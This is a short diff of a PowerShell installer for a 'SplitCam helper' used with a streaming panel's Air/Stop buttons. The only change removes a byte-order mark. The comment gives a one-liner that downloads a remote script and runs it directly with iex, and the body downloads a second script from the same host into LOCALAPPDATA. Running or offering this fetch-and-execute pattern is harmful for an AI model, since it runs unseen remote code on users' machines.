@@ -1,4 +1,4 @@
-﻿# 19.12 установка помощника SplitCam (кнопки Эфир/Стоп панели): iex (iwr -useb https://workadult.pro/reginaina/sc_inst.ps1).Content
+# 19.12 установка помощника SplitCam (кнопки Эфир/Стоп панели): iex (iwr -useb https://workadult.pro/reginaina/sc_inst.ps1).Content
 $d = Join-Path $env:LOCALAPPDATA 'WAsc'; New-Item -ItemType Directory -Force $d | Out-Null
 [Net.ServicePointManager]::SecurityProtocol = 'Tls12'
 Invoke-WebRequest -UseBasicParsing ('https://workadult.pro/reginaina/sc_helper.ps1?t=' + (Get-Random)) -OutFile "$d\sc.ps1"
